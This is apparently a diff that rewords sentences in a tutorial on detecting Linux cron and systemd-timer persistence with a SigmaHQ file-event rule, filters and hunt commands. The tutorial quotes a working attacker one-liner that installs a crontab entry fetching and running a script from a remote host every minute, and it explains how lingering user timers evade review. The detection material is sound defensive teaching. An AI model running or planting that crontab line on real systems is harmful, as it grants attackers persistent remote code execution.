@@ -13,7 +13,7 @@ attack: ["T1053.003", "T1053.006"]
 
 ## Persistence without root
 
-Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead, because `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
+Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
 
 Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux, Elastic Defend or auditd the source to build on. One rule catches the `crontab` command, an `echo >>` into `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files.
 
@@ -26,7 +26,7 @@ Both leave the same trace on disk, a new file in a directory the scheduler reads
 
 ## Common rule failures
 
-The rule below is SigmaHQ's [New Cron File Created](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml), trimmed to its selections. It was written on Debian, and the test events come from a mixed fleet of Ubuntu web servers and Red Hat database hosts.
+The rule below is SigmaHQ's [New Cron File Created](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml), trimmed to its selections. It was written on Debian. The test events come from a mixed fleet of Ubuntu web servers and Red Hat database hosts.
 
 ```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="7-18"
 title: New cron file created
@@ -58,7 +58,7 @@ level: low
 ]
 ```
 
-The Red Hat crontab and the user timer both get through, and the `dpkg` upgrade alerts. Before reading on, try to fix the selections so the two missed events match, then decide where the `dpkg` exclusion belongs.
+The Red Hat crontab and the user timer both get through. The `dpkg` upgrade alerts. Before reading on, try to fix the selections so the two missed events match, then decide where the `dpkg` exclusion belongs.
 
 ## How to fix it
 
@@ -118,7 +118,7 @@ filter:
   condition: not selection
 ```
 
-The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule, because SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. If your sensor reports the temporary name that `crontab` writes before it renames the file into place, the prefix match still holds, since that temporary file is written to the same spool directory.
+The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. If your sensor reports the temporary name that `crontab` writes before it renames the file into place, the prefix match still holds, since that temporary file is written to the same spool directory.
 
 ## Cron's own log line
 
@@ -126,7 +126,7 @@ Hosts without a file sensor still have one signal. When `crontab` installs a new
 
 ## Severity and hunting
 
-If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine, so you'll want this rule at medium. You can add a second rule at high that adds `User` values for web and database service accounts. A crontab for `www-data` or `apache` has no innocent explanation on a server built by configuration management.
+If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium. You can add a second rule at high that adds `User` values for web and database service accounts. A crontab for `www-data` or `apache` has no innocent explanation on a server built by configuration management.
 
 For a one-off hunt across hosts without a file sensor, you can list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers that `list-timers` only shows when you run it as their owner. You should read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
 
